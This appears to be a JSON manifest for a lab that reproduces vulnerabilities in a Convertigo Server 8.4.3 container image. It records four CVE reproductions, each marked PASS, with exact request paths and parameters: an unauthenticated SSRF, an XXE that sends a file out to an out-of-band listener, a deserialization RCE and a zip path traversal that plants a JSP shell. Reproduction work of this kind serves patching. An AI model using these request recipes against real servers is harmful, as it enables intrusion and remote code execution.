@@ -1,0 +1,82 @@
+{
+  "schema": 1,
+  "software": "Convertigo Server",
+  "version": "8.4.3",
+  "image": {
+    "tag": "convertigo:8.4.3",
+    "digest": "sha256:a4b7de4412e121e7b161039c75b8e45504d006f51eab81623baa56ad0e0f98c8",
+    "role": "repro",
+    "slimming": {
+      "profile": "repro-rebuild",
+      "before_bytes": 840193127,
+      "after_bytes": 506461151,
+      "methods": [
+        "multi-stage-build",
+        "jdk-to-jre-runtime-base",
+        "drop-build-download-layers",
+        "drop-tomcat-docs-examples-manager"
+      ],
+      "verified_digest": "sha256:a4b7de4412e121e7b161039c75b8e45504d006f51eab81623baa56ad0e0f98c8"
+    },
+    "tar_sha256": "24afe12247fb267f4acb18ea2daf37e46d0cc9733c3a916be1dfb58021d0accb",
+    "tar_bytes": 512890880
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-113640",
+      "title": "CVE-2026-113640 —— Convertigo Server 8.4.3 公共 HTTP 事务 __uri 参数未认证 SSRF（复现报告）",
+      "verdict": "PASS",
+      "evidence": "unauthenticated GET /convertigo/projects/ssrfdemo/.pxml with __project=ssrfdemo&__connector=httpconn&__transaction=fetchtx and __uri=http://127.0.0.1:8899/internal/secret -> HTTP 200 response contains INTERNAL-ONLY-SECRET internal-admin-token=flag{c8o-ssrf-internal-only}; control without __uri returned BENIGN-CONFIGURED-TARGET-OK; internal service is loopback-only (not reachable from host)",
+      "poc": "poc/cve-2026-113640.py",
+      "report": "REPORT-CVE-2026-113640.md",
+      "verified_on": "sha256:a4b7de4412e121e7b161039c75b8e45504d006f51eab81623baa56ad0e0f98c8",
+      "verified_at": "2026-12-31T07:21:00Z",
+      "nonce": "RV-d4f0618cf9f5ed4cf5f35b31",
+      "pcap": "evidence/CVE-2026-113640.pcap",
+      "pcap_sha256": "ccb072ced3ad2408e610211354f5d5622e8757ee099ea07f365ebd47eaaf6b33",
+      "pcap_packets": 44
+    },
+    {
+      "id": "CVE-2026-89220",
+      "verdict": "PASS",
+      "evidence": "unauthenticated GET /convertigo/projects/ssrfdemo/.pxml with __project=ssrfdemo&__connector=httpconn&__transaction=fetchtx and __handleComplex=true + XML parameter with external DTD -> Convertigo 8.4.3 XML parser fetched attacker OOB listener /evil.dtd and exfiltrated /etc/hostname content (f2a0ac1f81aa, target container hostname) to /leak?d=f2a0ac1f81aa; control without __handleComplex sent no OOB request; replay deterministic; SSRF to container-loopback-only http://127.0.0.1:8898/ exfiltrated BENIGN-CONFIGURED-TARGET-OK to listener",
+      "title": "CVE-2026-89220 —— Convertigo Server 8.4.3 公共请求 __handleComplex XML 外部实体注入（未认证 XXE 本地单行文件读取 + SSRF）（复现报告）",
+      "verified_on": "sha256:a4b7de4412e121e7b161039c75b8e45504d006f51eab81623baa56ad0e0f98c8",
+      "verified_at": "2026-12-31T08:07:31Z",
+      "nonce": "RV-111b722fdfe6849a2faed51e",
+      "poc": "poc/cve-2026-89220.py",
+      "report": "REPORT-CVE-2026-89220.md",
+      "pcap": "evidence/CVE-2026-89220.pcap",
+      "pcap_sha256": "2a5d3a5df613d312e4cba48328fa651677da751645d68736da0ecf1f2d360764",
+      "pcap_packets": 308
+    },
+    {
+      "id": "CVE-2026-113637",
+      "verdict": "PASS",
+      "evidence": "authenticated PROJECTS_VIEW-only user POST /convertigo/admin/services/projects.ImportURL with url=http://127.0.0.1:28080/w043evil.zip -> Convertigo 8.4.3 legacy XML project import deserialized the crafted <serializable> property (PriorityQueue+BeanComparator+external Xalan TemplatesImpl) and executed a shell command as the service account (uid=0(root) in container): proof file /w043-cve-2026-113637-rce-proof.txt served via Tomcat ROOT returns id/hostname output and changes on every trigger; controls: anonymous (no role defined) and HOME_VIEW-only (not sufficient rights) users denied, benign legacy XML import succeeded without code execution",
+      "title": "CVE-2026-113637 —— Convertigo Server 8.4.3 旧版 XML 工程导入不安全 Java 反序列化（PROJECTS_VIEW 认证用户 RCE）（复现报告）",
+      "verified_on": "sha256:a4b7de4412e121e7b161039c75b8e45504d006f51eab81623baa56ad0e0f98c8",
+      "verified_at": "2026-12-31T12:18:52Z",
+      "nonce": "RV-0946ba7b78de2b4ce17209a9",
+      "poc": "poc/cve-2026-113637.py",
+      "report": "REPORT-CVE-2026-113637.md",
+      "pcap": "evidence/CVE-2026-113637.pcap",
+      "pcap_sha256": "34aaf69cff2511b639bdedbebee71146b530d1ee4c188e7f83cbd6cab690038a",
+      "pcap_packets": 321
+    },
+    {
+      "id": "CVE-2026-113638",
+      "verdict": "PASS",
+      "evidence": "authenticated PROJECTS_VIEW-only user POST /convertigo/admin/services/projects.ImportURL with url=http://127.0.0.1:28080/w044trav.zip -> Convertigo 8.4.3 ZipUtils.expandZip extracted ../ traversal entries outside the project dir /workspace/projects/w044trav into /usr/local/tomcat/webapps/ROOT: proof file /w044-cve-2026-113638-proof.txt appeared (HTTP 404->200) and the written /w044-cve-2026-113638-shell.jsp executed commands as the service account (uid=0(root); per-run nonce markers W044RCE1/W044RCE2 echoed); controls: anonymous (no role defined) and HOME_VIEW-only (not sufficient rights) users denied, benign project archive import succeeded with no file written outside",
+      "title": "CVE-2026-113638 —— Convertigo Server 8.4.3 工程项目压缩包解压路径穿越（PROJECTS_VIEW 认证用户任意文件写 → RCE）（复现报告）",
+      "verified_on": "sha256:a4b7de4412e121e7b161039c75b8e45504d006f51eab81623baa56ad0e0f98c8",
+      "verified_at": "2026-12-31T12:39:13Z",
+      "nonce": "RV-c136e7aa6d963b345632281b",
+      "poc": "poc/cve-2026-113638.py",
+      "report": "REPORT-CVE-2026-113638.md",
+      "pcap": "evidence/CVE-2026-113638.pcap",
+      "pcap_sha256": "01bb0f63e24fb7ab7c664b027e3fae801a1598d4068d2680dce5edadeaf98d2d",
+      "pcap_packets": 326
+    }
+  ]
+}
